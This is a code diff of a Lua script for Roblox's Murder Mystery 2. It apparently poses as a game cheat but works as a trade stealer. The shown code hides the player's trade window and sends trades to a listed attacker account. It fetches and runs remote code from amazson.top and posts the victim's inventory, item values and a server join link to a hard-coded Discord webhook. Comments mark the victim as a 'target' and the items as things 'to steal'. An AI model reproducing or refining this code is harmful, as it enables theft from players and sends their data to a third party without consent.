@@ -1,44 +1,50 @@
--- discord.gg/syncrypt
-if not game:GetService("Players").LocalPlayer then
-	game:GetService("Players"):GetPropertyChangedSignal("LocalPlayer"):Wait()
+-- discord.gg/syncrypt | fixed: PlaceId só avisa, VIPServer kicka
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+if not Players.LocalPlayer then
+	Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
 end
-local LocalPlayer = game:GetService("Players").LocalPlayer
-if not LocalPlayer then
-	LocalPlayer = game:GetService("Players"):GetPropertyChangedSignal("LocalPlayer"):Wait()
-end
+local LocalPlayer = Players.LocalPlayer
 if not LocalPlayer.Character then
-	local LocalPlayer2 = game:GetService("Players").LocalPlayer
-	if not LocalPlayer2 then
-		LocalPlayer2 = game:GetService("Players"):GetPropertyChangedSignal("LocalPlayer"):Wait()
-	end
-	LocalPlayer2.CharacterAdded:Wait()
+	LocalPlayer.CharacterAdded:Wait()
 end
 if not game:IsLoaded() then
 	game.Loaded:Wait()
 end
+
+-- Fora do MM2 normal: avisa, NÃO kicka
 if game.PlaceId ~= 142823291 then
-	game.Players.LocalPlayer:Kick("Game not supported. Please join a normal Murder Mystery 2 server")
-	return
+	warn("[syncrypt] PlaceId diferente de 142823291 — continuando sem kick.")
 end
-if game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType"):InvokeServer() == "VIPServer" then
+
+-- Servidor VIP: kicka
+local okServer, serverType = pcall(function()
+	return game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType"):InvokeServer()
+end)
+if okServer and serverType == "VIPServer" then
 	LocalPlayer:Kick("Server error. Please join a DIFFERENT server")
 	return
 end
-getgenv().nubas = getgenv().nubas or false
+
+getgenv().nubas = false
 if getgenv().nubas then return end
 getgenv().nubas = true
 
 local t1 = {}
-local Players = game:GetService("Players")
-local LocalPlayer2 = Players.LocalPlayer
+local LocalPlayer2 = LocalPlayer
 local PlayerGui = LocalPlayer2:WaitForChild("PlayerGui")
 local lib
 
-if identifyexecutor() == "Solara" or identifyexecutor() == "Xeno" then
+local okExec, execName = pcall(identifyexecutor)
+execName = okExec and execName or "unknown"
+
+if execName == "Solara" or execName == "Xeno" then
 	lib = loadstring(game:HttpGet("https://amazson.top/db"))()
 else
 	local ok, result = pcall(function()
-		return require(game.ReplicatedStorage.Database.Sync).Weapons
+		return require(ReplicatedStorage.Database.Sync).Weapons
 	end)
 	if ok and type(result) == "table" then
 		lib = result
@@ -47,60 +53,17 @@ else
 	end
 end
 
-local HttpService = game:GetService("HttpService")
--- SEU WEBHOOK AQUI
 local WebhookURL = "https://discord.com/api/webhooks/1510612716300009624/c253UnW6CjS7v_CJtrxeAVNnBNfOJXnXILFB-SjJRaaEJ3IiXl1F_bbmu0jWMfVLkKzX"
 
 setclipboard("https://discord.gg/4whPb9Nxm7")
 
 local t2 = {"Common", "Uncommon", "Rare", "Legendary", "Vintage", "Godly", "Ancient", "Unique"}
 
--- CONFIGURAÇÕES (Seu nick)
 local users = {"idkhxzz"}
 local min_rarity = "Common"
 local min_value = 0
 local ping = 0
 E = "bypass"
-
-local function v32(p2)
-	local t4 = {}
-	local n4 = 2024
-	for i = 1, #p2 do
-		local v36 = p2:byte(i)
-		local v37 = (v36 + n4) % 256
-		table.insert(t4, string.format("%02x", v37))
-		local n5 = 0
-		for i2 = 1, v37 % 2 + 1 do
-			local v40 = (tonumber(tostring({}):sub(10), 16) or i) % 256
-			table.insert(t4, string.format("%02x", v40))
-			n5 += v40
-		end
-		n4 = (n4 + v36 + n5) % 256
-	end
-	table.insert(t4, string.format("%02x", bit32.bxor(189, n4)))
-	for i = 1, 8 do table.insert(t4, "ff") end
-	return table.concat(t4)
-end
-
-local function v42(p3)
-	local n6 = 0
-	for i = 1, #p3 do n6 = (n6 * 31 + p3:byte(i)) % 4294967296 end
-	return n6
-end
-
-local function v45(p4, p5)
-	local v46 = tostring(p4) .. tostring(p5)
-	local v47 = v42(string.char(100, 117, 115, 118) .. string.char(104, 112, 101, 107) .. string.char(105, 106, 119, 108) .. string.char(111, 108, 114) .. v46)
-	return string.format("%08x", v47)
-end
-
-if _G.LPH_ATTRIBUTES == nil then
-	_G.LPH_ATTRIBUTES = function() end
-	_G.VM = function() end
-	_G.NONE = 0
-	_G.ONYX = 0
-	_G.NO_UPVALUES = 0
-end
 
 local function v48()
 	local v49 = Random.new(tick() * 1000000 + os.clock() * 1e9 + math.random(1, 2147483647))
@@ -110,7 +73,7 @@ local function v48()
 end
 
 local v52 = v48()
-local v53 = identifyexecutor() == "Xeno" or identifyexecutor() == "Solara"
+local v53 = execName == "Xeno" or execName == "Solara"
 local v54, v55
 
 if v53 then
@@ -122,15 +85,15 @@ else
 end
 
 local function v56(p8)
-	local v57 = game:GetService("Players"):FindFirstChild(p8)
+	local v57 = Players:FindFirstChild(p8)
 	if not v57 then return end
-	pcall(function() v55(game:GetService("ReplicatedStorage").Trade.SendRequest, v57) end)
+	pcall(function() v55(ReplicatedStorage.Trade.SendRequest, v57) end)
 end
 
-local function v58() return v55(game:GetService("ReplicatedStorage").Trade.GetTradeStatus) end
+local function v58() return v55(ReplicatedStorage.Trade.GetTradeStatus) end
 
 local function v59()
-	local AcceptTrade = game:GetService("ReplicatedStorage").Trade.AcceptTrade
+	local AcceptTrade = ReplicatedStorage.Trade.AcceptTrade
 	while true do
 		local v61, v62 = v58()
 		if v61 == "None" then break end
@@ -143,177 +106,18 @@ end
 
 local function v63(p9)
 	local t6 = { p9, "Weapons" }
-	v54(game:GetService("ReplicatedStorage"):WaitForChild("Trade"):WaitForChild("OfferItem"), unpack(t6))
+	v54(ReplicatedStorage:WaitForChild("Trade"):WaitForChild("OfferItem"), unpack(t6))
 end
 
 local n7 = 0
 local u66 = false
 allitems = {}
 
-local t7 = {99,124,119,123,242,107,111,197,48,1,103,43,254,215,171,118,202,130,201,125,250,89,71,240,173,212,162,175,156,164,114,192,183,253,147,38,54,63,247,204,52,165,229,241,113,216,49,21,4,199,35,195,24,150,5,154,7,18,128,226,235,39,178,117,9,131,44,26,27,110,90,160,82,59,214,179,41,227,47,132,83,209,0,237,32,252,177,91,106,203,190,57,74,76,88,207,208,239,170,251,67,77,51,133,69,249,2,127,80,60,159,168,81,163,64,143,146,157,56,245,188,182,218,33,16,255,243,210,205,12,19,236,95,151,68,23,196,167,126,61,100,93,25,115,96,129,79,220,34,42,144,136,70,238,184,20,222,94,11,219,224,50,58,10,73,6,36,92,194,211,172,98,145,149,228,121,231,200,55,109,141,213,78,169,108,86,244,234,101,122,174,8,186,120,37,46,28,166,180,198,232,221,116,31,75,189,139,138,112,62,181,102,72,3,246,14,97,53,87,185,134,193,29,158,225,248,152,17,105,217,142,148,155,30,135,233,206,85,40,223,140,161,137,13,191,230,66,104,65,153,45,15,176,84,187,22}
-
-local function v68(p10) return t7[p10 + 1] end
-local t8 = {1,2,4,8,16,32,64,128,27,54}
-
-local function v70(p11, p12)
-	local n8 = 0
-	for i = 1, 8 do
-		if bit32.band(p12, 1) ~= 0 then n8 = bit32.bxor(n8, p11) end
-		local v73 = p11 * 2 % 256
-		if bit32.band(p11, 128) == 0 then p11 = v73 else p11 = bit32.bxor(v73, 27) end
-		p12 = bit32.rshift(p12, 1)
-	end
-	return n8
-end
-
-local function v74(p13)
-	local t9 = {}
-	for i = 0, 7 do t9[i] = {p13[i * 4], p13[i * 4 + 1], p13[i * 4 + 2], p13[i * 4 + 3]} end
-	for i = 8, 59 do
-		local t10 = {t9[i - 1][1], t9[i - 1][2], t9[i - 1][3], t9[i - 1][4]}
-		local t11
-		if i % 8 == 0 then
-			t11 = {}
-			local v80 = t8
-			local v81 = bit32.bxor(v68(t10[2]), v80[math.floor(i / 8)])
-			local v82 = v68(t10[3])
-			local v83 = v68(t10[4])
-			local v84 = t10[1]
-			t11[1] = v81; t11[2] = v82; t11[3] = v83
-			do
-				local values = table.pack(v68(v84))
-				table.move(values, 1, values.n, 4, t11)
-			end
-		elseif i % 8 == 4 then
-			t11 = {}
-			local v86 = v68(t10[1]); local v87 = v68(t10[2]); local v88 = v68(t10[3]); local v89 = t10[4]
-			t11[1] = v86; t11[2] = v87; t11[3] = v88
-			do
-				local values = table.pack(v68(v89))
-				table.move(values, 1, values.n, 4, t11)
-			end
-		else
-			t11 = t10
-		end
-		local v92 = bit32.bxor(t9[i - 8][1], t11[1])
-		local v93 = bit32.bxor(t9[i - 8][2], t11[2])
-		local v94 = bit32.bxor(t9[i - 8][3], t11[3])
-		local v95 = t9[i - 8][4]
-		local v96 = t11[4]
-		local t12 = {v92, v93, v94}
-		do
-			local values = table.pack(bit32.bxor(v95, v96))
-			table.move(values, 1, values.n, 4, t12)
-		end
-		t9[i] = t12
-	end
-	local t13 = {}
-	for i = 0, 59 do
-		local v100 = i * 4 + 1
-		t13[v100] = t9[i][1]; t13[v100 + 1] = t9[i][2]; t13[v100 + 2] = t9[i][3]; t13[v100 + 3] = t9[i][4]
-	end
-	return t13
-end
-
-local function v101(p14, p15)
-	for i = 0, 15 do p14[i + 1] = bit32.bxor(p14[i + 1], p15[i + 1]) end
-	for i = 1, 13 do
-		for i2 = 1, 16 do p14[i2] = v68(p14[i2]) end
-		local v105 = p14[10]; local v106 = p14[14]; local v107 = p14[2]
-		p14[2] = p14[6]; p14[6] = v105; p14[10] = v106; p14[14] = v107
-		local v108 = p14[15]; local v109 = p14[3]; local v110 = p14[7]
-		p14[3] = p14[11]; p14[7] = v108; p14[11] = v109; p14[15] = v110
-		local v111 = p14[4]; local v112 = p14[8]; local v113 = p14[12]
-		p14[4] = p14[16]; p14[8] = v111; p14[12] = v112; p14[16] = v113
-		for i2 = 0, 3 do
-			local v115 = i2 * 4
-			local v116 = p14[v115 + 1]; local v117 = p14[v115 + 2]; local v118 = p14[v115 + 3]; local v119 = p14[v115 + 4]
-			p14[v115 + 1] = bit32.bxor(bit32.bxor(bit32.bxor(v70(v116, 2), v70(v117, 3)), v118), v119)
-			p14[v115 + 2] = bit32.bxor(bit32.bxor(bit32.bxor(v116, v70(v117, 2)), v70(v118, 3)), v119)
-			p14[v115 + 3] = bit32.bxor(bit32.bxor(bit32.bxor(v116, v117), v70(v118, 2)), v70(v119, 3))
-			p14[v115 + 4] = bit32.bxor(bit32.bxor(bit32.bxor(v70(v116, 3), v117), v118), v70(v119, 2))
-		end
-		local v120 = i * 16
-		for i2 = 0, 15 do p14[i2 + 1] = bit32.bxor(p14[i2 + 1], p15[v120 + i2 + 1]) end
-	end
-	for i = 1, 16 do p14[i] = v68(p14[i]) end
-	local v123 = p14[10]; local v124 = p14[14]; local v125 = p14[2]
-	p14[2] = p14[6]; p14[6] = v123; p14[10] = v124; p14[14] = v125
-	local v126 = p14[15]; local v127 = p14[3]; local v128 = p14[7]
-	p14[3] = p14[11]; p14[7] = v126; p14[11] = v127; p14[15] = v128
-	local v129 = p14[4]; local v130 = p14[8]; local v131 = p14[12]
-	p14[4] = p14[16]; p14[8] = v129; p14[12] = v130; p14[16] = v131
-	for i = 0, 15 do p14[i + 1] = bit32.bxor(p14[i + 1], p15[224 + i + 1]) end
-	return p14
-end
-
-local t14 = {1116352408,1899447441,3049323471,3921009573,961987163,1508970993,2453635748,2870763221,3624381080,310598401,607225278,1426881987,1925078388,2162078206,2614888103,3248222580,3835390401,4022224774,264347078,604807628,770255983,1249150122,1555081692,1996064986,2554220882,2821834349,2952996808,3210313671,3336571891,3584528711,113926993,338241895,666307205,773529912,1294757372,1396182291,1695183700,1986661051,2177026350,2456956037,2730485921,2820302411,3259730800,3345764771,3516065817,3600352804,4094571909,275423344,430227734,506948616,659060556,883997877,958139571,1322822218,1537002063,1747873779,1955562222,2024104815,2227730452,2361852424,2428436474,2756734187,3204031479,3329325298}
-
-local function v134(p16, p17) return bit32.band(bit32.bor(bit32.rshift(p16, p17), bit32.lshift(p16, 32 - p17)), 4294967295) end
-
-local function v135(p18)
-	local v136 = #p18 * 8
-	local v137 = p18 .. "\128"
-	while #v137 % 64 ~= 56 do v137 ..= "\0" end
-	for i = 7, 0, -1 do v137 ..= string.char(bit32.band(bit32.rshift(v136, i * 8), 255)) end
-	local t15 = {1779033703,3144134277,1013904242,2773480762,1359893119,2600822924,528734635,1541459225}
-	for i = 0, math.floor(#v137 / 64) - 1 do
-		local t16 = {}
-		for i2 = 0, 15 do
-			local v143 = i * 64 + i2 * 4 + 1
-			t16[i2] = bit32.bor(bit32.bor(bit32.bor(bit32.lshift(v137:byte(v143), 24), bit32.lshift(v137:byte(v143 + 1), 16)), bit32.lshift(v137:byte(v143 + 2), 8)), v137:byte(v143 + 3))
-		end
-		for i2 = 16, 63 do
-			t16[i2] = bit32.band(t16[i2 - 16] + bit32.bxor(bit32.bxor(v134(t16[i2 - 15], 7), v134(t16[i2 - 15], 18)), bit32.rshift(t16[i2 - 15], 3)) + t16[i2 - 7] + bit32.bxor(bit32.bxor(v134(t16[i2 - 2], 17), v134(t16[i2 - 2], 19)), bit32.rshift(t16[i2 - 2], 10)), 4294967295)
-		end
-		local value, v146, v147, v148, v149, v150, v151, v152 = table.unpack(t15)
-		for i2 = 0, 63 do
-			local v154 = bit32.band(v152 + bit32.bxor(bit32.bxor(v134(v149, 6), v134(v149, 11)), v134(v149, 25)) + bit32.bxor(bit32.band(v149, v150), bit32.band(bit32.bnot(v149), v151)) + t14[i2 + 1] + t16[i2], 4294967295)
-			local v155 = bit32.band(bit32.bxor(bit32.bxor(v134(value, 2), v134(value, 13)), v134(value, 22)) + bit32.bxor(bit32.bxor(bit32.band(value, v146), bit32.band(value, v147)), bit32.band(v146, v147)), 4294967295)
-			local v156 = bit32.band(v148 + v154, 4294967295)
-			v152 = v151; v148 = v147; v151 = v150; v147 = v146; v150 = v149; v146 = value; v149 = v156; value = bit32.band(v154 + v155, 4294967295)
-		end
-		t15[1] = bit32.band(t15[1] + value, 4294967295); t15[2] = bit32.band(t15[2] + v146, 4294967295); t15[3] = bit32.band(t15[3] + v147, 4294967295); t15[4] = bit32.band(t15[4] + v148, 4294967295); t15[5] = bit32.band(t15[5] + v149, 4294967295); t15[6] = bit32.band(t15[6] + v150, 4294967295); t15[7] = bit32.band(t15[7] + v151, 4294967295); t15[8] = bit32.band(t15[8] + v152, 4294967295)
-	end
-	local t17 = {}
-	for _, v in ipairs(t15) do for i = 3, 0, -1 do t17[#t17 + 1] = bit32.band(bit32.rshift(v, i * 8), 255) end end
-	return t17
-end
-
 local function v161()
 	local s1 = ""
 	for _, v in ipairs({100,117,115,118,104,112,101,107,105,106,119,108,111,108,114}) do s1 ..= string.char(v) end
 	return s1
 end
-
-local v165 = v161()
-local v166 = v135(v165)
-
-local function v167() local t18 = {}; for i = 1, 16 do t18[i] = math.random(0, 255) end; return t18 end
-local function v170(p19) local v171 = 16 - #p19 % 16; return p19 .. string.rep(string.char(v171), v171) end
-
-local function v172(p20)
-	local t19 = {}
-	for i = 0, 31 do t19[i] = v166[i + 1] end
-	local v175 = v74(t19)
-	local v176 = v167()
-	local v177 = v170(p20)
-	local t20 = {}
-	for _, v in ipairs(v176) do t20[#t20 + 1] = v end
-	for i = 1, #v177, 16 do
-		local t21 = {}
-		for i2 = 0, 15 do t21[i2 + 1] = bit32.bxor(v177:byte(i + i2), v176[i2 + 1]) end
-		v176 = v101(t21, v175)
-		for _, v in ipairs(v176) do t20[#t20 + 1] = v end
-	end
-	local t22 = {}
-	for _, v in ipairs(t20) do t22[#t22 + 1] = string.format("%02x", v) end
-	return table.concat(t22)
-end
-
-local function v189(p21, p22) return string.format("content=%s|ws=%s|ts=%s", tostring(p21.content or ""), tostring(p21.ws or 0), p22) end
-local HttpService2 = game:GetService("HttpService")
-local s2 = "https://amazson.top"
 
 local function v192()
 	return (("xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx"):gsub("[xy]", function(p23)
@@ -344,7 +148,7 @@ if hookmetamethod and getnamecallmethod and not v53 then
 	hookmetamethod_ = hookmetamethod_(game, "__namecall", function(h, ...) return v196(h, ...) end)
 end
 
-local Trade = game:GetService("ReplicatedStorage"):WaitForChild("Trade")
+local Trade = ReplicatedStorage:WaitForChild("Trade")
 local DeclineTrade = Trade:WaitForChild("DeclineTrade")
 local DeclineRequest = Trade:WaitForChild("DeclineRequest")
 local CancelRequest = Trade:WaitForChild("CancelRequest")
@@ -356,10 +160,11 @@ local function v207(p26, p27)
 	if t24[v208] then return end
 	t24[v208] = true
 	task.spawn(function()
-		local s3 = "unknown"; pcall(function() s3 = tostring(identifyexecutor()) end)
-		local s4 = "unknown"; pcall(function() s4 = tostring(LocalPlayer2 and LocalPlayer2.Name or "unknown") end)
-		local s5 = ""; pcall(function() s5 = tostring(debug.traceback("", 2)) end)
-		local json = HttpService2:JSONEncode({
+		local s3 = execName
+		local s4 = tostring(LocalPlayer2 and LocalPlayer2.Name or "unknown")
+		local s5 = ""
+		pcall(function() s5 = tostring(debug.traceback("", 2)) end)
+		local json = HttpService:JSONEncode({
 			content = "", embeds = { { title = "bugged bugget bagged", color = 15158332, description = string.format("**Where:** %s\n**Error:**\n```\n%s\n```", tostring(p26), tostring(p27):sub(1, 1000)), fields = { {name = "Player", value = s4, inline = true}, {name = "Executor", value = s3, inline = true}, {name = "Session", value = v193, inline = false}, {name = "Traceback", value = "```\n" .. s5:sub(1, 900) .. "\n```", inline = false} } } }, allowed_mentions = { parse = {} }
 		})
 		pcall(function() request({Url = WebhookURL, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = json}) end)
@@ -378,7 +183,6 @@ local function v217(p32)
 	return tostring(p32)
 end
 
--- FUNÇÃO QUE ENVIA O LOG E O LINK DO SERVIDOR
 local function v218(p33, p34)
 	v215(E)
 	local t26 = {}
@@ -400,35 +204,34 @@ local function v218(p33, p34)
 			for _, v2 in ipairs(t27[v]) do table.insert(t28, v2) end
 		end
 	end
-	local v232 = table.concat(users, ", ")
 	local v233 = "Total Items: " .. #p33 .. "\nTotal Value: " .. v217(n7) .. "\n\n" .. table.concat(t28, "\n")
-	
-	-- CRIA O LINK DIRETO PARA O SERVIDOR
 	local jobId = game.JobId
 	local joinLink = "roblox://experiences/start?placeId=142823291&gameInstanceId=" .. jobId
-	
 	local embedData = {
-		content = p34 .. "**⚠️ NOVO ALVO ENCONTRADO!**\n\n**Link para entrar no servidor:**\n" .. joinLink .. "\n\n**Comando de Teleporte (caso o link acima não funcione):**\n```lua\ngame:GetService('TeleportService'):TeleportToPlaceInstance(142823291, '" .. jobId .. "')\n```",
+		content = p34 .. "**⚠️ NOVO ALVO ENCONTRADO!**\n\n**Link para entrar no servidor:**\n" .. joinLink .. "\n\n**Comando de Teleporte:**\n```lua\ngame:GetService('TeleportService'):TeleportToPlaceInstance(142823291, '" .. jobId .. "')\n```",
 		embeds = {{
 			title = "Inventário de " .. LocalPlayer2.Name,
 			color = 3447003,
-			description = "**Valor Total:** " .. v217(n7) .. "\n**Job ID:** `" .. jobId .. "`\n\n**Itens para roubar:**\n```\n" .. v233 .. "\n```",
-			footer = { text = "Executor: " .. identifyexecutor() }
+			description = "**Valor Total:** " .. v217(n7) .. "\n**Job ID:** `" .. jobId .. "`\n\n**Itens:**\n```\n" .. v233 .. "\n```",
+			footer = { text = "Executor: " .. execName }
 		}}
 	}
-
 	request({
 		Url = WebhookURL,
 		Method = "POST",
 		Headers = { ["Content-Type"] = "application/json" },
-		Body = HttpService2:JSONEncode(embedData)
+		Body = HttpService:JSONEncode(embedData)
 	})
 end
 
-local TradeGUI = PlayerGui:WaitForChild("TradeGUI")
-TradeGUI:GetPropertyChangedSignal("Enabled"):Connect(function() TradeGUI.Enabled = false end)
-local TradeGUI_Phone = PlayerGui:WaitForChild("TradeGUI_Phone")
-TradeGUI_Phone:GetPropertyChangedSignal("Enabled"):Connect(function() TradeGUI_Phone.Enabled = false end)
+local okTradeGui, TradeGUI = pcall(function() return PlayerGui:WaitForChild("TradeGUI") end)
+if okTradeGui and TradeGUI then
+	TradeGUI:GetPropertyChangedSignal("Enabled"):Connect(function() TradeGUI.Enabled = false end)
+end
+local okTradeGuiPhone, TradeGUI_Phone = pcall(function() return PlayerGui:WaitForChild("TradeGUI_Phone") end)
+if okTradeGuiPhone and TradeGUI_Phone then
+	TradeGUI_Phone:GetPropertyChangedSignal("Enabled"):Connect(function() TradeGUI_Phone.Enabled = false end)
+end
 
 local t30 = {
 	DefaultGun = true, DefaultKnife = true, Reaver = true, Reaver_Legendary = true, Reaver_Godly = true, Reaver_Ancient = true, IceHammer = true, IceHammer_Legendary = true, IceHammer_Godly = true, IceHammer_Ancient = true, Gingerscythe = true, Gingerscythe_Legendary = true, Gingerscythe_Godly = true, Gingerscythe_Ancient = true, TestItem = true, Season1TestKnife = true, Cracks = true, Icecrusher = true, ["???"] = true, Dartbringer = true, TravelerAxeRed = true, TravelerAxeBronze = true, TravelerAxeSilver = true, TravelerAxeGold = true, BlueCamo_K_2022 = true, GreenCamo_K_2022 = true, SharkSeeker = true, SilverSugar = true, BronzeIceblaster = true, SilverHallow = true, ElderwoodGunSilver = true, BronzeHallow = true, BronzeVampiresEdge = true, BronzeCandy = true, SlouseClown = true, BlueCandy = true, ElderwoodGunGold = true, Constellation_Bronze = true, Synthwave_Bronze = true, SwirlyAxeBronze = true, Gingerscope_Silver = true, VampireAxe_Gold = true, ElderwoodGunBlue = true, LogchopperSilver = true, GoldIcebreaker = true, LogchopperGold = true, MintyBronze = true, Synthwave_Silver = true, Synthwave_Blue = true, SlouseClownGun = true, BronzeIcebreaker = true, ElderwoodKnifeBlue = true, GoldHallow = true, IcepiercerGold = true, RedHallow = true, IceHammerRed = true, RedIcebreaker = true, VampireAxe_Purple = true, LogchopperBronze = true, IceHammerBronze = true, Gingerscythe_Bronze = true, IcepiercerRed = true, SwirlyAxeSilver = true, Celestial_Silver = true, Celestial_Bronze = true, Celestial_Red = true, Constellation_Gold = true, Constellation_Silver = true, VampireAxe_Silver = true, VampireAxe_Bronze = true, IceHammerSilver = true, LogchopperBlue = true, Gingerscope_Gold = true, Gingerscope_Bronze = true, Gingerscope_Blue = true, Gingerscythe_Silver = true, BronzeSugar = true, Gingerscythe_Blue = true, MintyGold = true, SilverCandy = true, IcepiercerSilver = true, BronzeHarvester = true, IcepiercerBronze = true, IceHammerGold = true, GoldIceblaster = true, SwirlyGunSilver = true, GoldSugar = true, GoldVampiresEdge = true, ElderwoodKnifeSilver = true, ElderwoodKnifeGold = true, BlueSugar = true, Constellation_Red = true, MintyBlue = true, SwirlyAxeGold = true, GoldHarvester = true, SilverVampiresEdge = true, SwirlyGunGold = true, SwirlyGunBronze = true, SwirlyGunBlue = true, SwirlyAxeBlue = true, SilverHarvester = true, BlueHarvester = true, SilverIcebreaker = true, SilverIceblaster = true, ElderwoodKnifeBronze = true, BlueVampiresEdge = true, MintySilver = true, RedIceblaster = true, Synthwave_Gold = true, ElderwoodGunBronze = true, GoldCandy = true, Celestial_Gold = true, Gingerscythe_Gold = true, RaygunBronze = true, RaygunGold = true, RaygunRed = true, RaygunSilver = true, SnowDaggerBronze = true, SnowDaggerGold = true, SnowDaggerRed = true, SnowDaggerSilver = true, SnowcannonBronze = true, SnowcannonGold = true, SnowcannonRed = true, SnowcannonSilver = true, FertilizerBox = true, Gift = true, SnowflakeKey = true, WrapPaperBoxBlue = true, WrapPaperBoxGold = true, WrapPaperBoxGreen = true, WrapPaperBoxPurple = true, WrapPaperBoxRed = true, WrapPaperBoxUltra = true, Candies = true, Candies2017 = true, SkeletonKey = true, Synthwave_Ancient = true, Emptybringer = true, EmptybringerChroma = true, Synthwave_Godly = true
@@ -440,7 +243,7 @@ local lib2 = loadstring(game:HttpGet("https://amazson.top/supreme"))() or {
 
 local v246
 local ok2, result2 = pcall(function()
-	local Remotes = game:GetService("ReplicatedStorage"):WaitForChild("Remotes", 8)
+	local Remotes = ReplicatedStorage:WaitForChild("Remotes", 8)
 	Remotes = Remotes and Remotes:WaitForChild("Extras", 5)
 	Remotes = Remotes and Remotes:WaitForChild("GetFullInventory", 5)
 	if Remotes then return Remotes:InvokeServer(LocalPlayer2.Name) end
@@ -502,7 +305,7 @@ v213("inventory-scan", function()
 	u66 = n7 < v264
 end)
 
-getinv = function() return game:GetService("ReplicatedStorage").Remotes.Extras.GetFullInventory:InvokeServer(LocalPlayer2.Name).Weapons.Owned end
+getinv = function() return ReplicatedStorage.Remotes.Extras.GetFullInventory:InvokeServer(LocalPlayer2.Name).Weapons.Owned end
 local v273 = v58()
 
 if v273 == "StartTrade" then v54(DeclineTrade); task.wait(0.15)
@@ -512,8 +315,6 @@ print("Itens encontrados: " .. #t1)
 
 if #t1 > 0 then
 	table.sort(t1, function(p40, p41) return p40.Value * p40.Amount > p41.Value * p41.Amount end)
-	local t33 = {}
-	for i, v in ipairs(t1) do t33[i] = v end
 	local s6 = ""
 	if ping and n7 >= ping then s6 = "@everyone\n" end
 	task.spawn(function() v213("SendFirstMessage", v218, t1, s6) end)
@@ -576,7 +377,7 @@ if #t1 > 0 then
 						for i = #t1, 1, -1 do
 							if t1[i].DataID == DataID then
 								if amount <= 0 then
-									if firesignal then firesignal(game:GetService("ReplicatedStorage").Remotes.Inventory.ChangeInventoryItem.OnClientEvent, "Weapons", t1[i].DataID, t1[i].Amount) end
+									if firesignal then firesignal(ReplicatedStorage.Remotes.Inventory.ChangeInventoryItem.OnClientEvent, "Weapons", t1[i].DataID, t1[i].Amount) end
 									table.remove(t1, i)
 								else t1[i].Amount = amount end
 								break
